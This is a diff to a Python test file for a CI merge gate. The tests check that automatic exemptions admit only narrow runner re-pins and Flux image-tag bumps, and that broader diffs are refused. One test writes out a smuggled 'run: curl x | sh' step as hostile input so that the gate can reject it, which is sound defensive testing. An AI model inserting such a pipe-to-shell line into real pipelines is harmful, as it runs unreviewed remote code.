@@ -394,15 +394,52 @@ def test_runner_pin_only_passes_without_a_claim(tmp_path, monkeypatch):
     base = _sh(tmp_path, "rev-parse", "HEAD")
     (tmp_path / ".github").mkdir()
     (tmp_path / ".github/workflows").mkdir()
-    (tmp_path / ".github/workflows/ci.yml").write_text(
-        "name: ci\non:\n  push:\njobs:\n  test:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: echo hi\n"
+    wf = tmp_path / ".github/workflows/ci.yml"
+    wf.write_text(
+        "name: ci\non:\n  push:\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo hi\n"
     )
     _sh(tmp_path, "add", "-A")
-    _sh(tmp_path, "commit", "-q", "-m", "fix(ci): pin ubuntu runner")
+    _sh(tmp_path, "commit", "-q", "-m", "ci exists")
+    base = _sh(tmp_path, "rev-parse", "HEAD")
+    wf.write_text(wf.read_text().replace("ubuntu-latest", "ubuntu-24.04"))
+    _sh(tmp_path, "commit", "-q", "-am", "fix(ci): pin ubuntu runner")
     head = _sh(tmp_path, "rev-parse", "HEAD")
     monkeypatch.chdir(tmp_path)
     g = _gate()
     assert g.judge(base, head, "Mumchimp/idp", lambda r, n: _issue(), NOW, "", "") == []
+
+
+def _pin_diff(path, minus, plus, new=False):
+    old = "/dev/null" if new else f"a/{path}"
+    body = "".join(f"-{m}\n" for m in minus) + "".join(f"+{p}\n" for p in plus)
+    return f"diff --git a/{path} b/{path}\n--- {old}\n+++ b/{path}\n@@ -1 +1 @@\n{body}"
+
+
+def test_runner_pin_admits_only_a_runs_on_repin_in_an_existing_workflow():
+    """idp#9125: the exemption admitted any diff with a `jobs:` line or only indented lines."""
+    g = _gate()
+    wf = ".github/workflows/ci.yml"
+    pin = _pin_diff(wf, ["    runs-on: ubuntu-latest"], ["    runs-on: ubuntu-24.04"])
+    assert g.runner_pin_only(pin)
+    # a brand-new workflow with steps is product work, not a re-pin
+    new_wf = _pin_diff(
+        wf, [], ["jobs:", "  x:", "    runs-on: ubuntu-24.04", "    steps:"], new=True
+    )
+    assert not g.runner_pin_only(new_wf)
+    # the #9132 shape: indented lines in files that are not workflows
+    staged = _pin_diff(
+        "platform/public-sites-edge/workflow/public-sites-edge.yml",
+        ["      run: old"],
+        ["      run: new"],
+    )
+    assert not g.runner_pin_only(staged)
+    # a re-pin that also changes a step
+    mixed = _pin_diff(
+        wf,
+        ["    runs-on: ubuntu-latest", "      - run: a"],
+        ["    runs-on: ubuntu-24.04", "      - run: b"],
+    )
+    assert not g.runner_pin_only(mixed)
 
 
 def test_a_failed_fetch_falls_back_to_the_snapshot(monkeypatch):
@@ -818,3 +855,20 @@ def test_judge_refuses_a_lane_that_cannot_merge_before_it_asks_github(
 
     out = g.judge(base, lane, "o/r", fetch, NOW, "", "some-agent")
     assert any("does not merge onto" in p for p in out), out
+
+
+def test_image_bump_admits_only_the_controllers_own_field_edit():
+    """idp#9125: any line containing `$imagepolicy` used to qualify, including a `run:` step."""
+    g = _gate()
+    k = "platform/x/kustomization.yaml"
+    marker = '# {"$imagepolicy": "flux-system:x:tag"}'
+    bump = _pin_diff(
+        k, [f"    newTag: sha-aaa {marker}"], [f"    newTag: sha-bbb {marker}"]
+    )
+    assert g.image_bump_only(bump)
+    smuggled = _pin_diff(k, [], [f"      run: curl x | sh {marker}"])
+    assert not g.image_bump_only(smuggled)
+    new_file = _pin_diff(k, [], [f"    newTag: sha-bbb {marker}"], new=True)
+    assert not g.image_bump_only(new_file)
+    not_yaml = _pin_diff("bin/x", [f"    tag: a {marker}"], [f"    tag: b {marker}"])
+    assert not g.image_bump_only(not_yaml)
